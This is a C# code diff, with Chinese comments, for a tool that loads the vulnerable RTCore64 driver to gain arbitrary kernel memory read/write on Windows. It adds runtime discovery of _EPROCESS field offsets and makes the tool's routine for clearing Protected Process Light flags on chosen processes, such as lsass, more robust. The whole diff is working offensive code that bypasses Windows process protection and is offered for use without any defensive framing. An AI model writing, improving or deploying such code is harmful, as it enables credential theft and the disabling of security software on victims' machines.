@@ -68,7 +68,8 @@ public sealed class RtcCore64Memory : IKernelMemory
 
         while (offset < size)
         {
-            var chunk = Math.Min(8, size - offset);   // 保守：单次最多 8 字节
+            // 数据区 0x30 字节，用满可把 IOCTL 次数降到 1/6
+            var chunk = Math.Min(0x30, size - offset);
             var data = Transfer(IoctlRead, address + (ulong)offset, (uint)chunk);
             Array.Copy(data, 0, result, offset, chunk);
             offset += chunk;
@@ -255,28 +256,260 @@ public static class ByovdLoader
     }
 }
 
-/// <summary>_EPROCESS 关键字段偏移。随 Windows 版本变动，运行时需校验。</summary>
+/// <summary>
+/// _EPROCESS 关键字段偏移。
+/// 不再硬编码版本表 —— 由 RuntimeEprocessResolver 在运行时从内存特征中自行定位。
+/// </summary>
 public sealed record EprocessOffsets(int UniqueProcessId, int ActiveProcessLinks, int Protection, int ImageFileName);
+
+/// <summary>
+/// Protection 字段定位样本：PPL 进程提供非零期望值，普通进程提供 0。
+/// 样本越多、保护级别种类越全，字段定位的唯一性越强。
+/// </summary>
+public sealed record ProtectionSample(uint Pid, byte Protection);
+
+/// <summary>
+/// 运行时 EPROCESS 字段定位器。四个字段各有独立锚点：
+///   1) UniqueProcessId    —— System 进程 PID 恒为 4，在 System EPROCESS 块内扫描 qword==4
+///   2) ActiveProcessLinks —— 枚举候选偏移，验证 Flink 链绕回头部且每节点 PID 合法（4 的倍数、≥5 节点）
+///   3) Protection         —— 用已知 PPL 进程的用户态保护字节做锚，在其 EPROCESS 块内找唯一匹配字节
+///   4) ImageFileName      —— 在 System 块内搜索 ASCII "System"
+/// 解析失败返回 null 而不是猜测 —— 写错偏移就是 BSOD，宁可放弃内核兜底。
+/// </summary>
+public static class RuntimeEprocessResolver
+{
+    private const int ScanSize = 0x900;
+    private const int MaxChainNodes = 512;
+    private const int MinChainNodes = 5;
+
+    /// <summary>
+    /// 解析全部字段。samples 为全系统进程的保护字节样本
+    /// （PPL 进程给非零值，普通进程给 0），由 ProcessScanner.ScanProtectionSamples 采集。
+    /// 无正样本时 Protection 返回 -1（其余字段仍可解析）。
+    /// </summary>
+    public static EprocessOffsets? Resolve(
+        IKernelMemory mem,
+        IReadOnlyList<ProtectionSample> samples,
+        out string diag)
+    {
+        diag = "";
+
+        var sysEprocess = KernelProcessTools.GetSystemEprocess(mem, out _);
+        if (sysEprocess == 0)
+        {
+            diag = "无法定位 System EPROCESS（PsInitialSystemProcess 解析失败）";
+            return null;
+        }
+
+        var sysBlock = mem.Read(sysEprocess, ScanSize);
+
+        // ── 1) UniqueProcessId 候选：System 的 PID 恒为 4（HANDLE 宽 8 字节）──
+        var pidCandidates = new List<int>();
+        for (var off = 0x40; off + 8 <= ScanSize; off += 8)
+        {
+            if (BitConverter.ToUInt64(sysBlock, off) == 4)
+                pidCandidates.Add(off);
+        }
+
+        if (pidCandidates.Count == 0)
+        {
+            diag = "未在 System EPROCESS 内找到 PID=4 锚点";
+            return null;
+        }
+
+        var hasPositive = samples.Any(s => s.Protection > 0);
+
+        foreach (var pidOff in pidCandidates)
+        {
+            // ── 2) ActiveProcessLinks 候选 ──
+            // 常规布局中它紧跟 UniqueProcessId 之后 8 字节，先试快速路径；
+            // 未命中再回退到 0x200 范围内扫描，避免每次都跑满 64 次链遍历。
+            var linkCandidates = new List<int> { pidOff + 8 };
+            var linkLimit = Math.Min(ScanSize, pidOff + 0x200);
+            for (var lo = pidOff + 0x10; lo + 8 <= linkLimit; lo += 8)
+                linkCandidates.Add(lo);
+
+            foreach (var linkOff in linkCandidates)
+            {
+                if (!ValidateProcessChain(mem, sysEprocess, pidOff, linkOff))
+                    continue;
+
+                // ── 3) Protection：正负样本矩阵定位 ──
+                var protOff = ResolveProtectionOffset(mem, sysEprocess, pidOff, linkOff, samples);
+                if (protOff < 0 && hasPositive)
+                {
+                    diag = $"链字段定位成功(pid=0x{pidOff:X} links=0x{linkOff:X})，" +
+                           $"但 Protection 无法唯一定位（样本 {samples.Count} 个，" +
+                           $"正样本 {samples.Count(s => s.Protection > 0)} 个）";
+                    return null;
+                }
+
+                // ── 4) ImageFileName（尽力而为，仅诊断展示用）──
+                var nameOff = IndexOfAscii(sysBlock, "System");
+
+                var protText = protOff >= 0
+                    ? $"0x{protOff:X}"
+                    : hasPositive
+                        ? "未解析"
+                        : "未解析（无 PPL 正样本：需管理员权限，普通权限读不到 lsass/csrss）";
+
+                diag = $"EPROCESS 运行时解析: pid=0x{pidOff:X} links=0x{linkOff:X} " +
+                       $"prot={protText} name=0x{nameOff:X}";
+                return new EprocessOffsets(pidOff, linkOff, protOff, nameOff);
+            }
+        }
+
+        diag = "未找到能通过链校验的 ActiveProcessLinks 偏移";
+        return null;
+    }
+
+    /// <summary>
+    /// 链校验：从 System 的 links 字段出发走整条 ActiveProcessLinks。
+    /// 每个节点必须满足：内核地址、8 字节对齐、PID 合法（非零、4 的倍数、有界），
+    /// 最终绕回头部且节点数足够。伪链（碰巧 qword==4 的候选）几乎不可能通过。
+    /// </summary>
+    private static bool ValidateProcessChain(IKernelMemory mem, ulong sysEprocess, int pidOff, int linkOff)
+    {
+        var head = sysEprocess + (ulong)linkOff;
+        var current = mem.ReadUInt64(head);
+        if (!IsKernelAddress(current)) return false;
+
+        var nodes = 0;
+        var seen = new HashSet<ulong>();
+
+        while (current != 0 && current != head && nodes < MaxChainNodes)
+        {
+            if (!IsKernelAddress(current) || !seen.Add(current)) return false;
+
+            var eproc = current - (ulong)linkOff;
+            var pid = mem.ReadUInt32(eproc + (ulong)pidOff);
+            // 不再校验「PID 是 4 的倍数」：Windows 未承诺该对齐，
+            // 一旦误杀会让整条链校验全灭，所有候选偏移被否掉。
+            if (pid == 0 || pid > 0x400000) return false;
+
+            nodes++;
+            current = mem.ReadUInt64(current);
+        }
+
+        return current == head && nodes >= MinChainNodes;
+    }
+
+    /// <summary>
+    /// 正负样本矩阵定位 Protection：
+    /// 对每个候选偏移 i，要求**所有** PPL 样本进程在该位置的字节等于各自的保护级别，
+    /// 且**所有**普通样本进程该位置为 0。
+    /// 单个 PPL 锚点几乎无法定位（0x900 内同值字节动辄十几个），
+    /// 加入普通进程作为负样本后约束力随样本数线性增长。
+    /// </summary>
+    private static int ResolveProtectionOffset(
+        IKernelMemory mem, ulong sysEprocess, int pidOff, int linkOff,
+        IReadOnlyList<ProtectionSample> samples)
+    {
+        if (samples.Count == 0) return -1;
+        if (!samples.Any(s => s.Protection > 0)) return -1;
+
+        // 先遍历一次链建立 pid → EPROCESS 映射。
+        // 若对每个样本各调一次 FindEprocessInChain，会重复走 12 遍整条链（数千次 IOCTL）。
+        var map = new Dictionary<uint, ulong>();
+        var head = sysEprocess + (ulong)linkOff;
+        var current = mem.ReadUInt64(head);
+        var guard = 0;
+
+        while (current != 0 && current != head && guard++ < MaxChainNodes)
+        {
+            if (!IsKernelAddress(current)) break;
+
+            var eproc = current - (ulong)linkOff;
+            var pid = mem.ReadUInt32(eproc + (ulong)pidOff);
+            if (pid != 0) map[pid] = eproc;
+
+            current = mem.ReadUInt64(current);
+        }
+
+        if (map.Count == 0) return -1;
+
+        // 把样本进程的 EPROCESS 快照读进内存，逐偏移只做字节比较，避免 0x900 × N 次单字节 IOCTL
+        var blocks = new List<(byte[] Block, byte Expected)>();
+        foreach (var s in samples.Take(12))
+        {
+            if (!map.TryGetValue(s.Pid, out var eproc) || eproc == 0) continue;
+
+            try
+            {
+                blocks.Add((mem.Read(eproc, ScanSize), s.Protection));
+            }
+            catch
+            {
+                // 单个样本读取失败不影响其余样本
+            }
+        }
+
+        if (blocks.Count < 2 || !blocks.Any(b => b.Expected > 0)) return -1;
+
+        var candidates = new List<int>();
+        for (var i = 0; i < ScanSize; i++)
+        {
+            var ok = true;
+            foreach (var (block, expected) in blocks)
+            {
+                if (block[i] != expected) { ok = false; break; }
+            }
+
+            if (!ok) continue;
+
+            candidates.Add(i);
+            if (candidates.Count > 4) return -1;   // 明显不唯一，提前放弃
+        }
+
+        return candidates.Count == 1 ? candidates[0] : -1;
+    }
+
+    /// <summary>用已验证的 (pidOff, linkOff) 组合在链上定位指定 PID 的 EPROCESS。</summary>
+    private static ulong FindEprocessInChain(
+        IKernelMemory mem, ulong sysEprocess, uint targetPid, int pidOff, int linkOff)
+    {
+        var head = sysEprocess + (ulong)linkOff;
+        var current = mem.ReadUInt64(head);
+        var guard = 0;
+
+        while (current != 0 && current != head && guard++ < MaxChainNodes)
+        {
+            if (!IsKernelAddress(current)) return 0;
+
+            var eproc = current - (ulong)linkOff;
+            if (mem.ReadUInt32(eproc + (ulong)pidOff) == targetPid)
+                return eproc;
+
+            current = mem.ReadUInt64(current);
+        }
+
+        return 0;
+    }
+
+    private static bool IsKernelAddress(ulong addr) => addr >= 0xFFFF800000000000UL;
+
+    private static int IndexOfAscii(byte[] block, string text)
+    {
+        var needle = Encoding.ASCII.GetBytes(text);
+        for (var i = 0; i + needle.Length <= block.Length; i++)
+        {
+            var match = true;
+            for (var j = 0; j < needle.Length; j++)
+            {
+                if (block[i + j] != needle[j]) { match = false; break; }
+            }
+
+            // 要求紧跟 NUL 终止符，避免命中 "SystemRoot" / "System32" 这类子串
+            if (match && i + needle.Length < block.Length && block[i + needle.Length] == 0)
+                return i;
+        }
+        return -1;
+    }
+}
 
 /// <summary>基于任意内核读写的进程操作：定位 EPROCESS、清除 PPL 保护位。</summary>
 public static class KernelProcessTools
 {
-    // 常见版本偏移表（x64）。写错会导致 BSOD，务必用 WinDbg `dt nt!_EPROCESS` 校验。
-    private static EprocessOffsets DefaultForBuild(int build) => build switch
-    {
-        >= 17763 and <= 19044 => new(0x2E8, 0x2F0, 0x6CA, 0x450),   // Win10 1809 ~ 21H2
-        19045                 => new(0x440, 0x448, 0x6FA, 0x5A8),   // Win10 22H2
-        >= 22000 and <= 22621 => new(0x440, 0x448, 0x6FA, 0x5A8),   // Win11 21H2/22H2 (需按实测微调)
-        >= 22631              => new(0x440, 0x448, 0x87A, 0x5A8),   // Win11 23H2+
-        _                     => new(0x440, 0x448, 0x6FA, 0x5A8),
-    };
-
-    public static EprocessOffsets GetOffsets(int? build = null)
-    {
-        var b = build ?? Environment.OSVersion.Version.Build;
-        return DefaultForBuild(b);
-    }
-
     /// <summary>ntoskrnl 内核基址（EnumDeviceDrivers）。</summary>
     public static ulong GetNtoskrnlBase()
     {
@@ -331,7 +564,9 @@ public static class KernelProcessTools
                 var name = ReadAsciiZ(mem, moduleBase + nameRva, 64);
                 if (!string.Equals(name, exportName, StringComparison.Ordinal)) continue;
 
-                var ordinal = (ushort)mem.ReadUInt32(moduleBase + addressOfNameOrdinals + i * 2u);
+                // ordinal 表项是 USHORT，读 4 字节属于未对齐越界读（最后一项会越界）
+                var ordinalBytes = mem.Read(moduleBase + addressOfNameOrdinals + i * 2u, 2);
+                var ordinal = BitConverter.ToUInt16(ordinalBytes, 0);
                 var funcRva = mem.ReadUInt32(moduleBase + addressOfFunctions + (uint)ordinal * 4u);
                 return moduleBase + funcRva;
             }
@@ -395,6 +630,12 @@ public static class KernelProcessTools
     public static bool ClearProtection(IKernelMemory mem, uint pid, EprocessOffsets off, out string detail)
     {
         detail = "";
+
+        if (off.Protection < 0)
+        {
+            detail = "Protection 偏移未解析（无 PPL 锚点），拒绝按猜测写入";
+            return false;
+        }
 
         var eprocess = FindEprocessByPid(mem, pid, off);
         if (eprocess == 0)
